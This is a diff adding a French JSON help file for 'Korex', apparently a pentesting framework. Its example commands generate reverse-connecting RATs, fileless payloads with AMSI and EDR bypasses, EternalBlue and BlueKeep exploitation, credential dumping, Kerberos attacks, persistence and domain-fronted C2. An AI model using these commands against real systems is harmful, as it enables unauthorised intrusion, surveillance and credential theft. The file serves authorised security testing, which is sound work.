@@ -1,0 +1,820 @@
+{
+  "version": "2.0",
+  "last_updated": "2026-02-20",
+  
+  "general": {
+    "name": "Korex",
+    "description": "Advanced Security Operations Framework - Menu interactif et exécution de commandes uniques pour les pentesters",
+    "version": "2.0",
+    "usage": "sudo korex [command] [options]",
+    "modes": {
+      "interactive": "sudo korex (lance le menu interactif)",
+      "single_command": "sudo korex <commande> [options] (exécute une commande unique)"
+    }
+  },
+
+  "interactive_mode": {
+    "title": "MODE INTERACTIF",
+    "description": "Menu principal avec navigation par numéros ou mots-clés",
+    "commands": {
+      "01": {
+        "name": "Reconnaissance",
+        "keyword": "recon",
+        "description": "Scan réseau avec Nmap, Rustscan, Masscan"
+      },
+      "02": {
+        "name": "Payload Factory",
+        "keyword": "payload",
+        "description": "Génération de payloads générique (msfvenom)"
+      },
+      "03": {
+        "name": "RATs Traditionnels",
+        "keyword": "traditional",
+        "description": "DarkComet, njRAT, NanoCore, QuasarRAT style"
+      },
+      "04": {
+        "name": "RATs C2 Modernes",
+        "keyword": "modern",
+        "description": "Cobalt Strike, Metasploit, Sliver, Mythic"
+      },
+      "05": {
+        "name": "RATs Fileless",
+        "keyword": "fileless",
+        "description": "PowerShell, WMI, Reflective DLL, .NET memory"
+      },
+      "06": {
+        "name": "C2 Controller",
+        "keyword": "c2",
+        "description": "Gestion des listeners Metasploit, Empire, Covenant"
+      },
+      "07": {
+        "name": "Session Aggregator",
+        "keyword": "sessions",
+        "description": "Vue unifiée de toutes les sessions actives"
+      },
+      "08": {
+        "name": "Exploitation",
+        "keyword": "exploit",
+        "description": "Scan de vulnérabilités et exploitation automatique"
+      },
+      "09": {
+        "name": "Post-Exploitation",
+        "keyword": "postex",
+        "description": "Énumération, privesc, persistence, mimikatz"
+      },
+      "10": {
+        "name": "Report Engine",
+        "keyword": "report",
+        "description": "Génération de rapports HTML, PDF, TXT"
+      },
+      "11": {
+        "name": "C2 Intégrations",
+        "keyword": "c2integrations",
+        "description": "Intégrations Sliver, Mythic, Covenant"
+      },
+      "12": {
+        "name": "Évasion Tools",
+        "keyword": "evasion",
+        "description": "PEzor, ScareCrow, AMSI.fail"
+      },
+      "13": {
+        "name": "Pivoting",
+        "keyword": "pivoting",
+        "description": "Chisel, Ligolo, SOCKS Proxy"
+      },
+      "14": {
+        "name": "Post-Ex Avancé",
+        "keyword": "postex-adv",
+        "description": "BloodHound, Rubeus, Seatbelt"
+      },
+      "15": {
+        "name": "OpSec",
+        "keyword": "opsec",
+        "description": "Beacon jitter, Domain fronting, Encryption, Key rotation"
+      },
+      "98": {
+        "name": "Help",
+        "keyword": "help",
+        "description": "Affiche la documentation complète"
+      },
+      "99": {
+        "name": "Exit",
+        "keyword": "exit",
+        "description": "Quitter Korex"
+      }
+    },
+    "navigation": {
+      "back": "Revenir au menu principal",
+      "clear": "Nettoyer l'écran",
+      "exit": "Quitter le module"
+    }
+  },
+
+  "command_mode": {
+    "title": "MODE COMMANDE UNIQUE",
+    "syntax": "sudo korex <commande> [options]",
+    "description": "Exécute une commande sans entrer dans le menu interactif",
+    "global_options": {
+      "--help": "Affiche l'aide",
+      "--version": "Affiche la version",
+      "--check-deps": "Vérifie les dépendances",
+      "--update": "Met à jour Korex",
+      "--paths": "Affiche les chemins d'installation"
+    },
+    "commands": {
+      "recon": {
+        "description": "Lance un scan réseau",
+        "options": {
+          "--target": "IP ou range (ex: 192.168.1.1 ou 192.168.1.0/24)",
+          "--ports": "Ports à scanner (ex: 80,443 ou 1-1000)",
+          "--quick": "Scan rapide (top 100 ports)",
+          "--full": "Scan complet (tous les ports)",
+          "--os-detection": "Détection d'OS",
+          "--output": "Fichier de sortie"
+        },
+        "examples": [
+          "sudo korex recon --target 192.168.1.1",
+          "sudo korex recon --target 192.168.1.0/24 --quick",
+          "sudo korex recon --target 10.0.0.1 --ports 80,443,8080 --os-detection"
+        ]
+      },
+      "payload": {
+        "description": "Génère un payload générique (msfvenom)",
+        "options": {
+          "--os": "Cible (windows, linux, android, macos)",
+          "--arch": "Architecture (x86, x64)",
+          "--lhost": "IP du listener",
+          "--lport": "Port du listener",
+          "--type": "Type de payload (meterpreter, empire, custom)",
+          "--obfuscate": "Niveau d'obfuscation (light, medium, heavy)",
+          "--format": "Format de sortie (exe, dll, ps1, py, raw, apk)",
+          "--output": "Fichier de sortie"
+        },
+        "examples": [
+          "sudo korex payload --os windows --lhost 10.0.0.1 --lport 4444",
+          "sudo korex payload --os linux --lhost 10.0.0.1 --lport 5555 --obfuscate heavy",
+          "sudo korex payload --os android --lhost 10.0.0.1 --lport 6666 --format apk"
+        ]
+      },
+      "traditional": {
+        "description": "Génère un RAT traditionnel (DarkComet, njRAT style)",
+        "options": {
+          "--template": "Template (darkcomet, njrat, nanocore, quasar)",
+          "--lhost": "IP du serveur C2",
+          "--lport": "Port du serveur C2",
+          "--mode": "Mode (reverse ou bind, défaut: reverse)",
+          "--mutex": "Nom du mutex",
+          "--persist": "Méthode de persistence (registry, task)"
+        },
+        "examples": [
+          "sudo korex traditional --template darkcomet --lhost 10.0.0.1 --lport 5555",
+          "sudo korex traditional --template njrat --lhost 10.0.0.1 --lport 5556 --persist registry",
+          "sudo korex traditional --template quasar --lhost 10.0.0.1 --lport 5557"
+        ]
+      },
+      "modern": {
+        "description": "Génère un RAT pour C2 moderne (Cobalt Strike, Sliver)",
+        "options": {
+          "--framework": "Framework (metasploit, cobaltstrike, sliver, mythic)",
+          "--lhost": "IP du serveur C2",
+          "--lport": "Port du serveur C2",
+          "--type": "Type de payload (reverse_tcp, reverse_https, reverse_dns)",
+          "--beacon": "Activer le mode beaconing",
+          "--sleep": "Temps de sommeil (secondes)",
+          "--jitter": "Jitter (pourcentage)"
+        },
+        "examples": [
+          "sudo korex modern --framework metasploit --lhost 10.0.0.1 --lport 443",
+          "sudo korex modern --framework sliver --lhost 10.0.0.1 --lport 8443 --beacon",
+          "sudo korex modern --framework mythic --lhost 10.0.0.1 --lport 8080"
+        ]
+      },
+      "fileless": {
+        "description": "Génère un RAT fileless/memory-resident",
+        "options": {
+          "--technique": "Technique (powershell, wmi, reflective_dll, dotnet, macro)",
+          "--lhost": "IP du serveur C2",
+          "--lport": "Port du serveur C2",
+          "--amsi-bypass": "Inclure un AMSI bypass"
+        },
+        "examples": [
+          "sudo korex fileless --technique powershell --lhost 10.0.0.1 --lport 8080 --amsi-bypass",
+          "sudo korex fileless --technique wmi --lhost 10.0.0.1 --lport 8081",
+          "sudo korex fileless --technique macro --lhost 10.0.0.1 --lport 8082"
+        ]
+      },
+      "c2": {
+        "description": "Gère les C2 frameworks",
+        "options": {
+          "--list": "Liste les listeners actifs",
+          "--start": "Démarre un listener (metasploit, empire, covenant)",
+          "--stop": "Arrête un listener (ID ou 'all')",
+          "--framework": "Framework à utiliser",
+          "--lhost": "IP d'écoute",
+          "--lport": "Port d'écoute"
+        },
+        "examples": [
+          "sudo korex c2 --list",
+          "sudo korex c2 --start metasploit --lport 4444",
+          "sudo korex c2 --stop 1",
+          "sudo korex c2 --stop all"
+        ]
+      },
+      "sessions": {
+        "description": "Gère toutes les sessions actives",
+        "options": {
+          "--list": "Liste toutes les sessions",
+          "--interact": "ID de session à utiliser",
+          "--command": "Commande à exécuter sur la session",
+          "--upload": "Fichier à uploader (local:remote)",
+          "--download": "Fichier à downloader (remote:local)",
+          "--kill": "Tue une session (ID ou 'all')"
+        },
+        "examples": [
+          "sudo korex sessions --list",
+          "sudo korex sessions --interact MSF-01",
+          "sudo korex sessions --interact MSF-01 --command whoami",
+          "sudo korex sessions --upload /tmp/script.ps1:C:\\Windows\\Temp\\",
+          "sudo korex sessions --kill MSF-01"
+        ]
+      },
+      "exploit": {
+        "description": "Exploitation automatique",
+        "options": {
+          "--target": "IP cible",
+          "--vuln": "Vulnérabilité à exploiter (eternalblue, bluekeep, etc.)",
+          "--port": "Port spécifique",
+          "--lhost": "IP du listener",
+          "--lport": "Port du listener",
+          "--bruteforce": "Service à bruteforcer (ssh, rdp, ftp)"
+        },
+        "examples": [
+          "sudo korex exploit --target 192.168.1.105 --vuln eternalblue",
+          "sudo korex exploit --target 192.168.1.110 --vuln bluekeep --lhost 10.0.0.1",
+          "sudo korex exploit --target 192.168.1.120 --bruteforce ssh"
+        ]
+      },
+      "postex": {
+        "description": "Post-exploitation basique",
+        "options": {
+          "--session": "ID de session",
+          "--module": "Module à exécuter (winpeas, linpeas, mimikatz, bloodhound)",
+          "--upload": "Fichier à uploader",
+          "--download": "Fichier à downloader",
+          "--persist": "Méthode de persistance (registry, task, service)"
+        },
+        "examples": [
+          "sudo korex postex --session MSF-01 --module winpeas",
+          "sudo korex postex --session MSF-01 --module mimikatz",
+          "sudo korex postex --session MSF-01 --persist registry"
+        ]
+      },
+      "report": {
+        "description": "Génération de rapports",
+        "options": {
+          "--format": "Format (html, pdf, txt, json)",
+          "--output": "Fichier de sortie",
+          "--template": "Template (professional, executive, technical, simple)",
+          "--title": "Titre du rapport",
+          "--author": "Auteur du rapport"
+        },
+        "examples": [
+          "sudo korex report --format html --output /tmp/rapport.html",
+          "sudo korex report --format pdf --output /tmp/rapport.pdf --template professional",
+          "sudo korex report --format txt --output /tmp/rapport.txt --title Pentest"
+        ]
+      },
+      "sliver": {
+        "description": "Intégration Sliver C2",
+        "options": {
+          "--generate": "Génère un implant",
+          "--os": "OS cible (windows, linux, darwin)",
+          "--lhost": "IP du serveur",
+          "--lport": "Port du serveur",
+          "--list-sessions": "Liste les sessions",
+          "--interact": "Interagit avec une session"
+        },
+        "examples": [
+          "sudo korex sliver --generate --os windows --lhost 10.0.0.1 --lport 4444",
+          "sudo korex sliver --list-sessions",
+          "sudo korex sliver --interact 123456"
+        ]
+      },
+      "mythic": {
+        "description": "Intégration Mythic C2",
+        "options": {
+          "--auth": "S'authentifier",
+          "--generate": "Génère un payload",
+          "--payload-type": "Type de payload (poseidon, apollo)",
+          "--list-callbacks": "Liste les callbacks"
+        },
+        "examples": [
+          "sudo korex mythic --auth --username admin --password pass",
+          "sudo korex mythic --generate --payload-type poseidon",
+          "sudo korex mythic --list-callbacks"
+        ]
+      },
+      "covenant": {
+        "description": "Intégration Covenant C2",
+        "options": {
+          "--auth": "S'authentifier",
+          "--list-grunts": "Liste les grunts",
+          "--create-listener": "Crée un listener",
+          "--port": "Port du listener"
+        },
+        "examples": [
+          "sudo korex covenant --auth --username admin --password pass",
+          "sudo korex covenant --list-grunts",
+          "sudo korex covenant --create-listener --port 443"
+        ]
+      },
+      "amsifail": {
+        "description": "Générateur AMSI bypass",
+        "options": {
+          "--bypass": "Type (amsi, wldp, etw, combined)",
+          "--technique": "Technique (reflection, patching, registry)",
+          "--format": "Format (powershell, csharp)"
+        },
+        "examples": [
+          "sudo korex amsifail --bypass amsi",
+          "sudo korex amsifail --bypass combined --format csharp"
+        ]
+      },
+      "pezor": {
+        "description": "Obfuscation PE avec PEzor",
+        "options": {
+          "--input": "Fichier d'entrée",
+          "--output": "Fichier de sortie",
+          "--techniques": "Techniques (unhook, antidebug, syscalls)"
+        },
+        "examples": [
+          "sudo korex pezor --input payload.exe --output obfuscated.exe",
+          "sudo korex pezor --input payload.exe --techniques unhook,syscalls"
+        ]
+      },
+      "scarecrow": {
+        "description": "Générateur EDR bypass",
+        "options": {
+          "--type": "Type (binary, dll, shellcode, powershell)",
+          "--lhost": "IP du listener",
+          "--lport": "Port du listener",
+          "--domain": "Domaine pour signature"
+        },
+        "examples": [
+          "sudo korex scarecrow --type binary --lhost 10.0.0.1 --lport 4444",
+          "sudo korex scarecrow --type dll --lhost 10.0.0.1 --lport 5555 --domain microsoft.com"
+        ]
+      },
+      "chisel": {
+        "description": "Tunnel SOCKS5",
+        "options": {
+          "--server": "Démarrer le serveur",
+          "--port": "Port du serveur",
+          "--client": "Générer commande client",
+          "--server-ip": "IP du serveur"
+        },
+        "examples": [
+          "sudo korex chisel --server --port 8080",
+          "sudo korex chisel --client --server-ip 10.0.0.1 --port 8080"
+        ]
+      },
+      "ligolo": {
+        "description": "Pivoting avancé",
+        "options": {
+          "--proxy": "Démarrer le proxy",
+          "--port": "Port du proxy",
+          "--agent": "Générer un agent",
+          "--os": "OS pour l'agent",
+          "--route": "Ajouter une route (CIDR)"
+        },
+        "examples": [
+          "sudo korex ligolo --proxy --port 11601",
+          "sudo korex ligolo --agent --os windows",
+          "sudo korex ligolo --route 192.168.1.0/24"
+        ]
+      },
+      "bloodhound": {
+        "description": "Collecte AD",
+        "options": {
+          "--sharphound": "Collecte via SharpHound",
+          "--session": "Session ID",
+          "--python": "Collecte via BloodHound.py",
+          "--domain": "Domaine",
+          "--username": "Nom d'utilisateur",
+          "--password": "Mot de passe"
+        },
+        "examples": [
+          "sudo korex bloodhound --sharphound --session MSF-01",
+          "sudo korex bloodhound --python --domain example.com --username user --password pass"
+        ]
+      },
+      "rubeus": {
+        "description": "Attaques Kerberos",
+        "options": {
+          "--kerberoast": "Kerberoast",
+          "--session": "Session ID",
+          "--asreproast": "AS-REP Roast",
+          "--dump-tickets": "Dump tickets",
+          "--golden": "Golden ticket"
+        },
+        "examples": [
+          "sudo korex rubeus --kerberoast --session MSF-01",
+          "sudo korex rubeus --asreproast --session MSF-01",
+          "sudo korex rubeus --dump-tickets --session MSF-01"
+        ]
+      },
+      "seatbelt": {
+        "description": "Énumération Windows",
+        "options": {
+          "--command": "Commande à exécuter",
+          "--session": "Session ID",
+          "--group": "Groupe de commandes"
+        },
+        "examples": [
+          "sudo korex seatbelt --command SystemInfo --session MSF-01",
+          "sudo korex seatbelt --group security --session MSF-01"
+        ]
+      },
+      "jitter": {
+        "description": "Configuration beacon jitter",
+        "options": {
+          "--generate": "Génère un intervalle",
+          "--beacon-id": "ID du beacon",
+          "--config": "Voir configuration",
+          "--set": "Modifier paramètre"
+        },
+        "examples": [
+          "sudo korex jitter --generate --beacon-id test",
+          "sudo korex jitter --config",
+          "sudo korex jitter --set base_interval=60 jitter_percent=20"
+        ]
+      },
+      "fronting": {
+        "description": "Domain fronting",
+        "options": {
+          "--test": "Tester un fronting",
+          "--front": "Domaine front-end",
+          "--target": "Domaine cible",
+          "--find": "Trouver fronting fonctionnel"
+        },
+        "examples": [
+          "sudo korex fronting --test --front cloudfront.net --target google.com",
+          "sudo korex fronting --find --target microsoft.com"
+        ]
+      },
+      "encrypt": {
+        "description": "Chiffrement",
+        "options": {
+          "--generate-key": "Générer une clé",
+          "--encrypt": "Chiffrer des données",
+          "--decrypt": "Déchiffrer",
+          "--data": "Données à traiter",
+          "--key": "ID de la clé"
+        },
+        "examples": [
+          "sudo korex encrypt --generate-key",
+          "sudo korex encrypt --encrypt --data secret --key sym_123"
+        ]
+      },
+      "rotate": {
+        "description": "Rotation des clés",
+        "options": {
+          "--status": "Statut du service",
+          "--start": "Démarrer le service",
+          "--stop": "Arrêter le service",
+          "--rotate": "Effectuer rotation"
+        },
+        "examples": [
+          "sudo korex rotate --status",
+          "sudo korex rotate --start",
+          "sudo korex rotate --rotate"
+        ]
+      }
+    }
+  },
+
+  "modules_detail": {
+    "recon": {
+      "name": "Reconnaissance",
+      "description": "Module de scan réseau utilisant Nmap, Rustscan et Masscan",
+      "tools": ["nmap", "rustscan", "masscan"],
+      "features": [
+        "Scan de ports TCP/UDP",
+        "Détection de services",
+        "Détection d'OS",
+        "Scripts NSE",
+        "Scan rapide ou complet"
+      ],
+      "output": "Résultats sauvegardés dans /usr/share/korex/reports/recon/"
+    },
+    "payload_factory": {
+      "name": "Payload Factory (générique)",
+      "description": "Générateur de payloads générique utilisant msfvenom",
+      "tools": ["msfvenom", "donut", "veil", "shellter", "upx"],
+      "features": [
+        "Génération multi-plateforme",
+        "Obfuscation multi-niveaux",
+        "Conversion EXE → shellcode"
+      ],
+      "output": "Payloads sauvegardés dans /usr/share/korex/payloads/"
+    },
+    "traditional_rat": {
+      "name": "RATs Traditionnels",
+      "description": "Générateur de RATs style DarkComet, njRAT, NanoCore, Quasar",
+      "templates": ["darkcomet", "njrat", "nanocore", "quasar"],
+      "features": [
+        "Fonctionnement en espace utilisateur",
+        "Communication TCP simple",
+        "Interface graphique de contrôle",
+        "Keylogger, Webcam, File Manager",
+        "Peu ou pas d'obfuscation"
+      ],
+      "output": "Payloads dans /usr/share/korex/payloads/traditional/"
+    },
+    "modern_rat": {
+      "name": "RATs C2 Modernes",
+      "description": "Intégration avec frameworks C2 avancés",
+      "frameworks": ["metasploit", "cobaltstrike", "sliver", "mythic"],
+      "features": [
+        "Chiffrement fort",
+        "Beaconing intelligent (sleep + jitter)",
+        "Communication HTTPS/DNS",
+        "Architecture modulaire"
+      ],
+      "output": "Payloads dans /usr/share/korex/payloads/modern_c2/"
+    },
+    "fileless_rat": {
+      "name": "RATs Fileless",
+      "description": "RATs memory-resident pour évasion EDR",
+      "techniques": ["powershell", "wmi", "reflective_dll", "dotnet", "macro"],
+      "features": [
+        "Pas d'exécutable sur disque",
+        "Injection en mémoire",
+        "AMSI bypass",
+        "Utilisation de PowerShell ou WMI",
+        "Très orienté évasion"
+      ],
+      "output": "Scripts dans /usr/share/korex/payloads/fileless/"
+    },
+    "c2_controller": {
+      "name": "C2 Controller",
+      "description": "Gestion centralisée des C2 frameworks",
+      "tools": ["metasploit", "empire", "covenant", "sliver"],
+      "features": [
+        "Démarrage/arrêt de listeners",
+        "Configuration automatique",
+        "Multi-frameworks simultanés"
+      ]
+    },
+    "session_aggregator": {
+      "name": "Session Aggregator",
+      "description": "Vue unifiée de toutes les sessions actives",
+      "features": [
+        "Agrégation Metasploit + Empire + Covenant",
+        "Interaction unifiée",
+        "Commandes à distance",
+        "Transfert de fichiers",
+        "Screenshot à distance"
+      ]
+    },
+    "exploitation": {
+      "name": "Exploitation",
+      "description": "Scan de vulnérabilités et exploitation automatique",
+      "tools": ["metasploit", "nmap vuln scripts", "hydra", "medusa"],
+      "features": [
+        "Scan de vulnérabilités",
+        "Exploitation automatique (EternalBlue, BlueKeep)",
+        "Bruteforce de services"
+      ]
+    },
+    "postex": {
+      "name": "Post-Exploitation",
+      "description": "Module de post-exploitation avancée",
+      "tools": ["winpeas", "linpeas", "mimikatz", "bloodhound"],
+      "features": [
+        "Énumération système",
+        "Escalade de privilèges",
+        "Extraction de credentials",
+        "Mouvement latéral",
+        "Persistence"
+      ]
+    },
+    "report_engine": {
+      "name": "Report Engine",
+      "description": "Générateur de rapports professionnels",
+      "features": [
+        "Rapports HTML, PDF, TXT, JSON",
+        "Templates multiples (professionnel, exécutif, technique)",
+        "Graphiques intégrés (barres, camemberts, courbes)",
+        "Synthèse exécutive",
+        "Détails techniques",
+        "Screenshots intégrés",
+        "Recommandations de remédiation"
+      ],
+      "output": "Rapports sauvegardés dans /usr/share/korex/reports/"
+    },
+    "sliver": {
+      "name": "Sliver C2 Integration",
+      "description": "Intégration avec le framework C2 Sliver",
+      "features": [
+        "Génération d'implants",
+        "Gestion de sessions",
+        "Beaconing",
+        "Multi-plateforme"
+      ]
+    },
+    "mythic": {
+      "name": "Mythic C2 Integration",
+      "description": "Intégration avec Mythic C2 Framework",
+      "features": [
+        "API REST",
+        "Génération de payloads",
+        "Gestion des callbacks",
+        "Profils C2 personnalisables"
+      ]
+    },
+    "covenant": {
+      "name": "Covenant C2 Integration",
+      "description": "Intégration avec Covenant C2 (.NET)",
+      "features": [
+        "Gestion des grunts",
+        "Listeners HTTP/HTTPS",
+        "Launchers multiples",
+        "Tâches et commandes"
+      ]
+    },
+    "amsifail": {
+      "name": "AMSI.fail Integration",
+      "description": "Générateur de bypass AMSI, WLDP, ETW",
+      "features": [
+        "Bypass AMSI par réflexion",
+        "Bypass WLDP",
+        "Bypass ETW",
+        "Plusieurs formats (PowerShell, C#)"
+      ]
+    },
+    "pezor": {
+      "name": "PEzor Integration",
+      "description": "Obfuscation et packing de PE",
+      "features": [
+        "Unhook EDR",
+        "Anti-debug",
+        "Appels système directs",
+        "Compression UPX"
+      ]
+    },
+    "scarecrow": {
+      "name": "ScareCrow Integration",
+      "description": "Générateur de payloads EDR bypass",
+      "features": [
+        "Binaires Windows",
+        "DLLs",
+        "Shellcode",
+        "Scripts PowerShell",
+        "Signature numérique"
+      ]
+    },
+    "chisel": {
+      "name": "Chisel Integration",
+      "description": "Tunnel TCP sur HTTP avec SOCKS5",
+      "features": [
+        "Serveur/Client",
+        "Mode reverse",
+        "Proxy SOCKS5",
+        "Authentification"
+      ]
+    },
+    "ligolo": {
+      "name": "Ligolo-ng Integration",
+      "description": "Pivoting avancé avec interface TUN",
+      "features": [
+        "Interface TUN",
+        "Routage automatique",
+        "Proxy SOCKS5",
+        "Multi-plateforme"
+      ]
+    },
+    "bloodhound": {
+      "name": "BloodHound Integration",
+      "description": "Collecte de données Active Directory",
+      "features": [
+        "SharpHound (Windows)",
+        "BloodHound.py (Linux)",
+        "Import automatique",
+        "Analyse des relations AD"
+      ]
+    },
+    "rubeus": {
+      "name": "Rubeus Integration",
+      "description": "Attaques Kerberos",
+      "features": [
+        "Kerberoast",
+        "AS-REP Roast",
+        "Pass-the-ticket",
+        "Golden/Silver tickets",
+        "Surveillance Kerberos"
+      ]
+    },
+    "seatbelt": {
+      "name": "Seatbelt Integration",
+      "description": "Énumération Windows avancée",
+      "features": [
+        "Informations système",
+        "Configuration sécurité",
+        "Fichiers sensibles",
+        "Registre",
+        "Services et tâches"
+      ]
+    },
+    "beacon_jitter": {
+      "name": "Beacon Jitter",
+      "description": "Gestion avancée des intervalles de beaconing",
+      "features": [
+        "Jitter uniforme",
+        "Jitter gaussien",
+        "Jitter exponentiel",
+        "Marche aléatoire",
+        "Adaptatif",
+        "Évitement de patterns"
+      ]
+    },
+    "domain_fronting": {
+      "name": "Domain Fronting",
+      "description": "Masquage des communications via CDN",
+      "features": [
+        "Support CloudFront",
+        "Support Azure CDN",
+        "Support Akamai",
+        "Support CloudFlare",
+        "Support Fastly",
+        "Rotation automatique"
+      ]
+    },
+    "encryption": {
+      "name": "Encryption Manager",
+      "description": "Gestion du chiffrement des communications",
+      "features": [
+        "Chiffrement symétrique (AES, Fernet, ChaCha20)",
+        "Chiffrement asymétrique (RSA)",
+        "Dérivation de clés (PBKDF2)",
+        "Hachage (SHA256, SHA512, BLAKE2)"
+      ]
+    },
+    "key_rotation": {
+      "name": "Key Rotation",
+      "description": "Rotation automatique des clés de chiffrement",
+      "features": [
+        "Rotation planifiée",
+        "Gestion des versions",
+        "Révocation",
+        "Nettoyage automatique",
+        "Registre des clés"
+      ]
+    }
+  },
+
+  "faq": [
+    {
+      "question": "Comment lancer Korex ?",
+      "answer": "sudo korex (mode interactif) ou sudo korex <commande> (mode commande unique)"
+    },
+    {
+      "question": "Quelles sont les nouvelles fonctionnalités de la version 2.0 ?",
+      "answer": "Intégrations C2 (Sliver, Mythic, Covenant), outils d'évasion (PEzor, ScareCrow, AMSI.fail), pivoting (Chisel, Ligolo), post-exploitation avancée (BloodHound, Rubeus, Seatbelt), et modules OpSec (jitter, domain fronting, chiffrement, rotation de clés)."
+    },
+    {
+      "question": "Où sont sauvegardés les payloads ?",
+      "answer": "Dans /usr/share/korex/payloads/ avec sous-dossiers: traditional/, modern_c2/, fileless/"
+    },
+    {
+      "question": "Comment utiliser les intégrations C2 ?",
+      "answer": "Les intégrations sont accessibles via les commandes sliver, mythic, covenant. Ex: korex sliver --generate --os windows"
+    },
+    {
+      "question": "Comment configurer le beacon jitter ?",
+      "answer": "Utilisez la commande jitter: korex jitter --set base_interval=60 jitter_percent=20"
+    },
+    {
+      "question": "Comment générer un rapport PDF ?",
+      "answer": "korex report --format pdf --output rapport.pdf --template professional"
+    },
+    {
+      "question": "Les outils d'évasion sont-ils installés automatiquement ?",
+      "answer": "Oui, l'installateur télécharge et installe PEzor, ScareCrow et autres outils dans /opt/korex-tools/"
+    },
+    {
+      "question": "Comment mettre à jour Korex ?",
+      "answer": "korex --update ou git pull && sudo ./install.sh"
+    }
+  ],
+
+  "troubleshooting": {
+    "permission_denied": "Lancez Korex avec sudo",
+    "tool_not_found": "Installez l'outil manquant avec apt install <tool> ou via l'installateur automatique",
+    "no_sessions": "Vérifiez que vos listeners sont actifs avec 'korex c2 --list'",
+    "compilation_error": "Pour les RATs traditionnels, installez mono-complete: sudo apt install mono-complete",
+    "pdf_error": "Installez WeasyPrint: pip install weasyprint && sudo apt install python3-cairo python3-pango",
+    "sliver_not_found": "Installez Sliver: korex installers/tool_installer.py --install sliver",
+    "c2_connection_error": "Vérifiez que le serveur C2 est démarré et accessible"
+  }
+}
